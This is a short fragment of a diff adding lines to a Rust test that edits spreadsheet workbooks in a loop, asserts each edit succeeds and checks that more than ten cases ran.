+        let done = edit(&book.xlsx, r#"{ "heseb": 1 }"#, &is_closed());
+        assert!(done.is_ok(), "{name}: {:?}", done.err());
+        seen += 1;
+    }
+    assert!(seen > 10, "{seen}");
 }
